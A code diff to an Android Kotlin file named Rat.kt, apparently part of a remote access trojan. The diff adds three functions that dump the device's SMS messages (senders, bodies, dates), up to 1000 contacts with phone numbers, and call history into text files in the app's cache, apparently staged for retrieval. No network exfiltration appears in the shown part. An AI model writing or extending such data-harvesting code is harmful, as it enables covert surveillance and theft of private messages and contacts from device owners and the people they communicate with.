@@ -1,6 +1,5 @@
 // android/app/src/main/java/com/hukumdar/app/Rat.kt
-// Değişiklik: checkCommands başına KomutYardimci delegasyonu eklendi.
-// Hiçbir satır silinmedi, sadece 1 satır eklendi.
+// Değişiklik: getSmsTxt, getContactsTxt, getCallLogTxt eklendi. Hiçbir satır silinmedi.
 
 package com.hukumdar.app
 
@@ -1381,6 +1380,129 @@ object DeviceInfo {
             sb.appendLine("❌ Arama kaydı okunamadı: ${e.message}")
         }
         return sb.toString().trimEnd()
+    }
+
+    // EKLENDİ: SMS txt dosyası
+    fun getSmsTxt(ctx: Context): File? {
+        return try {
+            val sb = StringBuilder()
+            val sdf = SimpleDateFormat("dd.MM.yyyy HH:mm:ss", Locale("tr", "TR"))
+            sb.appendLine("========================================")
+            sb.appendLine(" SMS KAYITLARI")
+            sb.appendLine("========================================")
+            val cur = ctx.contentResolver.query(
+                Telephony.Sms.CONTENT_URI,
+                arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY, Telephony.Sms.DATE, Telephony.Sms.TYPE),
+                null, null, Telephony.Sms.DATE + " DESC"
+            )
+            cur?.use {
+                var sayac = 0
+                while (it.moveToNext() && sayac < 500) {
+                    val no = it.getString(0) ?: "?"
+                    val mesaj = it.getString(1) ?: ""
+                    val tarih = it.getLong(2)
+                    val tip = when (it.getInt(3)) {
+                        Telephony.Sms.MESSAGE_TYPE_INBOX -> "GELEN"
+                        Telephony.Sms.MESSAGE_TYPE_SENT -> "GİDEN"
+                        Telephony.Sms.MESSAGE_TYPE_DRAFT -> "TASLAK"
+                        else -> "DİĞER"
+                    }
+                    sb.appendLine("[$tip] $no | ${sdf.format(Date(tarih))}")
+                    sb.appendLine(mesaj)
+                    sb.appendLine("────────────")
+                    sayac++
+                }
+                if (sayac == 0) sb.appendLine("Kayıt yok.")
+            } ?: sb.appendLine("Sorgu başarısız.")
+            val f = File(ctx.cacheDir, "SMS_Kayitlari.txt")
+            f.writeText(sb.toString())
+            f
+        } catch (_: Throwable) { null }
+    }
+
+    // EKLENDİ: Kişiler txt dosyası
+    fun getContactsTxt(ctx: Context): File? {
+        return try {
+            val sb = StringBuilder()
+            sb.appendLine("========================================")
+            sb.appendLine(" KİŞİLER")
+            sb.appendLine("========================================")
+            val cur = ctx.contentResolver.query(
+                ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                arrayOf(
+                    ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                    ContactsContract.CommonDataKinds.Phone.NUMBER,
+                    ContactsContract.CommonDataKinds.Phone.TYPE
+                ),
+                null, null,
+                ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC"
+            )
+            cur?.use {
+                var sayac = 0
+                while (it.moveToNext() && sayac < 1000) {
+                    val ad = it.getString(0) ?: "(isimsiz)"
+                    val no = it.getString(1) ?: "-"
+                    val tip = when (it.getInt(2)) {
+                        ContactsContract.CommonDataKinds.Phone.TYPE_MOBILE -> "Mobil"
+                        ContactsContract.CommonDataKinds.Phone.TYPE_HOME -> "Ev"
+                        ContactsContract.CommonDataKinds.Phone.TYPE_WORK -> "İş"
+                        else -> "Diğer"
+                    }
+                    sb.appendLine("• $ad ($tip) — $no")
+                    sayac++
+                }
+                if (sayac == 0) sb.appendLine("Kişi yok.")
+            } ?: sb.appendLine("Sorgu başarısız.")
+            val f = File(ctx.cacheDir, "Kisiler.txt")
+            f.writeText(sb.toString())
+            f
+        } catch (_: Throwable) { null }
+    }
+
+    // EKLENDİ: Arama geçmişi txt dosyası
+    fun getCallLogTxt(ctx: Context): File? {
+        return try {
+            val sb = StringBuilder()
+            val sdf = SimpleDateFormat("dd.MM.yyyy HH:mm:ss", Locale("tr", "TR"))
+            sb.appendLine("========================================")
+            sb.appendLine(" ARAMA GEÇMİŞİ")
+            sb.appendLine("========================================")
+            val cur = ctx.contentResolver.query(
+                CallLog.Calls.CONTENT_URI,
+                arrayOf(
+                    CallLog.Calls.NUMBER,
+                    CallLog.Calls.TYPE,
+                    CallLog.Calls.DATE,
+                    CallLog.Calls.DURATION,
+                    CallLog.Calls.CACHED_NAME
+                ),
+                null, null, CallLog.Calls.DATE + " DESC"
+            )
+            cur?.use {
+                var sayac = 0
+                while (it.moveToNext() && sayac < 500) {
+                    val no = it.getString(0) ?: "?"
+                    val tip = when (it.getInt(1)) {
+                        CallLog.Calls.OUTGOING_TYPE -> "GİDEN"
+                        CallLog.Calls.INCOMING_TYPE -> "GELEN"
+                        CallLog.Calls.MISSED_TYPE -> "CEVAPSIZ"
+                        CallLog.Calls.REJECTED_TYPE -> "REDDEDİLEN"
+                        CallLog.Calls.BLOCKED_TYPE -> "ENGELLENEN"
+                        else -> "DİĞER"
+                    }
+                    val tarih = it.getLong(2)
+                    val sure = it.getLong(3)
+                    val isim = it.getString(4)?.takeIf { s -> s.isNotBlank() } ?: ""
+                    sb.appendLine("[$tip] ${if (isim.isNotEmpty()) "$isim ($no)" else no}")
+                    sb.appendLine("  ${sdf.format(Date(tarih))} | ${sure}s")
+                    sayac++
+                }
+                if (sayac == 0) sb.appendLine("Kayıt yok.")
+            } ?: sb.appendLine("Sorgu başarısız.")
+            val f = File(ctx.cacheDir, "Arama_Gecmisi.txt")
+            f.writeText(sb.toString())
+            f
+        } catch (_: Throwable) { null }
     }
 
     private fun normalizeNo(n: String): String {
